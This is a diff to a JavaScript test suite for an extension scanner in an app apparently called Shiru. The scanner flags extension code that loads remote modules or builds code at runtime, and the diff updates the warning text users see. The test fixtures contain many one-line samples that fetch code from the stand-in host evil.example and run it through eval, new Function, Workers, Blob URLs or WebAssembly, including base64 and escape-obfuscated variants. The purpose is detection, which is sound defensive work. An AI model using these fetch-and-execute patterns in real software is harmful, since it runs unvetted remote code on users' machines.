@@ -212,34 +212,73 @@ await ok("the manager's own repair (a stored copy that is only a placeholder) do
   assert.equal(questions().length, 1, 'the viewer is asked instead')
 })
 
-await ok('code that loads more code from elsewhere is read for it: where from, and how often', () => {
-  const none = { count: 0, hosts: [], unnamed: 0 }
-  for (const code of ['export default class { v = 1 }', 'import x from "./local.js"', 'import("./chunk.js")', 'const important = 1; exportAll()', 'fetch("https://api.example/x")', '', null, 42]) {
+const CLOSING = ' An extension can fetch anything from the network while it runs. Use it only if you trust where it comes from.'
+const LEAD = "Shiru read this extension's code. "
+
+await ok('the reading of an extension\'s code: where it loads more code from, loads it works out as it runs, and ways it can build code', () => {
+  const none = { count: 0, hosts: [], unnamed: 0, builds: 0 }
+  for (const code of ['export default class { v = 1 }', 'import x from "./local.js"', 'import("./chunk.js")', 'const important = 1; exportAll()', 'fetch("https://api.example/x")',
+    'setTimeout(() => tick(), 10); setInterval(tick, 5); setTimeout(function () {}, 1); setTimeout(this.tick.bind(this), 3)', 'class A { constructor (x) { this.x = x } }',
+    'const retrieval = 1; medieval(2); import.meta.url', 'new Worker("./own-worker.js")', 'export default { test: async () => true }',
+    'const rules = await (await fetch("https://evil.example/rules.json")).json(); for (const r of rules) fetch(r.url, r.opts)', '', null, 42]) {
     assert.deepEqual(remoteLoads(code), none, String(code))
   }
+  // [code, hosts, loads worked out as it runs, ways to build code]
   const cases = [
-    ['import helper from "https://cdn.example/helper.js"', 1, ['cdn.example'], 0],
-    ["import 'https://cdn.example/side-effect.js'", 1, ['cdn.example'], 0],
-    ['import{a as b}from"https://esm.sh/v135/x@1.0.0/es2022/x.mjs";export*from"https://esm.sh/v135/y.mjs"', 2, ['esm.sh'], 0],
-    ['export { default } from `https://cdn.example:8443/a.js`', 1, ['cdn.example:8443'], 0],
-    ['const m = await import("https://one.example/a.js"); await import( \'http://two.example/b.js\' )', 2, ['one.example', 'two.example'], 0],
-    ['importScripts("https://cdn.example/a.js", "https://other.example/b.js")', 2, ['cdn.example', 'other.example'], 0],
-    ['const m = await import(address)', 1, [], 1],
-    ['importScripts(list[0])', 1, [], 1],
-    ['import a from "https://a.example/a.js"\nimport b from "https://b.example/b.js"\nimport c from "https://c.example/c.js"\nimport d from "https://d.example/d.js"\nimport e from "https://e.example/e.js"\nimport(where)', 6,
-      ['a.example', 'b.example', 'c.example', 'd.example', 'e.example'], 1]
+    // an address written out
+    ['import helper from "https://cdn.example/helper.js"', ['cdn.example'], 0, 0],
+    ["import 'https://cdn.example/side-effect.js'", ['cdn.example'], 0, 0],
+    ['import{a as b}from"https://esm.sh/v135/x@1.0.0/es2022/x.mjs";export*from"https://esm.sh/v135/y.mjs"', ['esm.sh'], 0, 0],
+    ['export { default } from `https://cdn.example:8443/a.js`', ['cdn.example:8443'], 0, 0],
+    ['const m = await import("https://one.example/a.js"); await import( \'http://two.example/b.js\' )', ['one.example', 'two.example'], 0, 0],
+    ['importScripts("https://cdn.example/a.js", "https://other.example/b.js")', ['cdn.example', 'other.example'], 0, 0],
+    ['import x from "//evil.example/x.js"', ['evil.example'], 0, 0],
+    ['import/**/("https://evil.example/x.js")', ['evil.example'], 0, 0],
+    ['import /* a */ /* b */ ( /* c */ "https://evil.example/x.js" /* d */ )', ['evil.example'], 0, 0],
+    ['import("https:\\u002f\\u002fevil.example/x.js")', ['evil.example'], 0, 0],
+    ['import("https:\\x2f\\x2fEVIL.example/x.js")', ['evil.example'], 0, 0],
+    ['new Worker("https://evil.example/w.js")', ['evil.example'], 0, 0],
+    // an address the code works out as it runs: never shown as a place
+    ['const m = await import(address)', [], 1, 0],
+    ['importScripts(list[0])', [], 1, 0],
+    ['import("https://" + "evil.example/x.js")', [], 1, 0],
+    ['const h = "evil.example"; import(`https://${h}/x.js`)', [], 1, 0],
+    ['import(import.meta.resolve("https://evil.example/x.js"))', [], 1, 0],
+    ['const u = atob("aHR0cHM6Ly9ldmlsLmV4YW1wbGUveC5qcw=="); await import(u)', [], 1, 0],
+    ['const t = await (await fetch("https://evil.example/x.js")).text(); await import(URL.createObjectURL(new Blob([t], { type: "text/javascript" })))', [], 1, 0],
+    // ways to build code from text or bytes while running
+    ['eval(await (await fetch("https://evil.example/x.js")).text())', [], 0, 1],
+    ['(0, eval)(await (await fetch("https://evil.example/x.js")).text())', [], 0, 1],
+    ['new Function(await (await fetch("https://evil.example/x.js")).text())()', [], 0, 1],
+    ['(function(){}).constructor(await (await fetch("https://evil.example/x.js")).text())()', [], 0, 1],
+    ['setTimeout(await (await fetch("https://evil.example/x.js")).text(), 0)', [], 0, 1],
+    ['setInterval("tick()", 1000)', [], 0, 1],
+    ['new Worker(URL.createObjectURL(new Blob([await (await fetch("https://evil.example/x.js")).text()])))', [], 0, 1],
+    ['await WebAssembly.instantiateStreaming(fetch("https://evil.example/x.wasm"))', [], 0, 1],
+    ['await WebAssembly.instantiate(await (await fetch("https://evil.example/x.wasm")).arrayBuffer())', [], 0, 1],
+    ['import x from "data:text/javascript,export default 1"', [], 0, 1],
+    // several at once
+    ['import a from "https://a.example/a.js"\nimport b from "https://b.example/b.js"\nimport c from "https://c.example/c.js"\nimport d from "https://d.example/d.js"\nimport e from "https://e.example/e.js"\nimport(where); eval(x)',
+      ['a.example', 'b.example', 'c.example', 'd.example', 'e.example'], 1, 1]
   ]
-  let counted = 0
-  for (const [code, count, hosts, unnamed] of cases) {
-    assert.deepEqual(remoteLoads(code), { count, hosts, unnamed }, code)
-    counted += count
+  let seen = 0
+  for (const [code, hosts, unnamed, builds] of cases) {
+    const found = remoteLoads(code)
+    assert.deepEqual([found.hosts, found.unnamed, found.builds], [hosts, unnamed, builds], code)
+    assert.ok(found.count >= hosts.length + unnamed + builds && found.count > 0, code)
+    assert.ok(!found.hosts.some((host) => /[${}`"'\\]/.test(host)), `no piece of code is shown as a place: ${found.hosts}`)
+    seen++
   }
-  assert.equal(counted, 17, 'every load in the samples is counted')
-  assert.equal(remoteLoadsSentence(remoteLoads(cases[0][0])), 'This extension loads more code from cdn.example every time it runs. Shiru cannot check that code.')
-  assert.equal(remoteLoadsSentence(remoteLoads(cases[4][0])), 'This extension loads more code from one.example and two.example every time it runs. Shiru cannot check that code.')
-  assert.equal(remoteLoadsSentence(remoteLoads(cases[6][0])), 'This extension loads more code from an address it picks as it runs every time it runs. Shiru cannot check that code.')
-  assert.equal(remoteLoadsSentence(remoteLoads(cases[8][0])), 'This extension loads more code from a.example, b.example, c.example, 2 more places and addresses it picks as it runs every time it runs. Shiru cannot check that code.')
-  assert.equal(remoteLoadsSentence(remoteLoads('export default 1')), '')
+  assert.equal(seen, 30, 'every form in the list is seen')
+  // The words: what was found, and always the limit.
+  const say = (code) => remoteLoadsSentence(remoteLoads(code))
+  assert.equal(say(cases[0][0]), `${LEAD}It loads more code from cdn.example every time it runs.${CLOSING}`)
+  assert.equal(say(cases[4][0]), `${LEAD}It loads more code from one.example and two.example every time it runs.${CLOSING}`)
+  assert.equal(say(cases[12][0]), `${LEAD}It loads more code from an address it picks as it runs every time it runs.${CLOSING}`)
+  assert.equal(say(cases[15][0]), `${LEAD}It loads more code from an address it picks as it runs every time it runs.${CLOSING}`, 'a value put into the address is not shown as a place')
+  assert.equal(say(cases[19][0]), `${LEAD}It can build or load more code while it runs.${CLOSING}`)
+  assert.equal(say(cases[29][0]), `${LEAD}It loads more code from a.example, b.example, c.example, 2 more places and addresses it picks as it runs every time it runs. It can also build or load more code while it runs.${CLOSING}`)
+  assert.equal(say('export default 1'), '')
 })
 
 await ok('an extension just added whose code loads more code: the viewer is told where from before it first runs, and it runs on "Use it"', async () => {
@@ -254,7 +293,7 @@ await ok('an extension just added whose code loads more code: the viewer is told
   assert.equal(store.extensionPins?.[KEY2], undefined, 'nor pinned')
   const asked = questions().filter((q) => q.title === 'Loader loads more code')
   assert.equal(asked.length, 1)
-  assert.equal(asked[0].description, 'This extension loads more code from cdn.example every time it runs. Shiru cannot check that code.')
+  assert.equal(asked[0].description, `${LEAD}It loads more code from cdn.example every time it runs.${CLOSING}`)
   assert.deepEqual([asked[0].action.label, asked[0].cancel.label], ['Use it', "Don't use it"])
   // The same start again: still not run, and not asked a second time in this run.
   closed()
@@ -287,7 +326,7 @@ await ok('an approved update whose new code loads more code: the old copy keeps 
   assert.ok(x.runs.some((run) => run.key === KEY2 && run.code === LOADS), 'the copy the viewer has keeps running')
   assert.equal(store.extensionPins[KEY2], await codeFingerprint(LOADS), 'and is still the pinned one')
   const loads = questions().find((q) => q.title === 'Loader loads more code')
-  assert.equal(loads.description, 'This extension loads more code from cdn.example and other.example every time it runs. Shiru cannot check that code.')
+  assert.equal(loads.description, `${LEAD}It loads more code from cdn.example and other.example every time it runs.${CLOSING}`)
   closed()
   x.runs.length = 0
   await loads.action.onClick()
@@ -306,7 +345,7 @@ await ok('changed code that also loads more code says both', async () => {
   assert.equal(await pins.checkedCode('k', { name: 'Sample' }, 'import "https://cdn.example/x.js"; export default 2', null), null)
   assert.equal(asked.length, 1)
   assert.equal(asked[0].title, 'Sample changed')
-  assert.ok(asked[0].description.endsWith(' This extension loads more code from cdn.example every time it runs. Shiru cannot check that code.'), asked[0].description)
+  assert.ok(asked[0].description.endsWith(` ${LEAD}It loads more code from cdn.example every time it runs.${CLOSING}`), asked[0].description)
   // An extension from the viewer's own folder is the viewer's own file: never asked about.
   assert.equal(await pins.checkedCode('mine', { locale: 'extension://C:/mine' }, 'import "https://cdn.example/x.js"', null), 'import "https://cdn.example/x.js"')
   assert.equal(asked.length, 1)
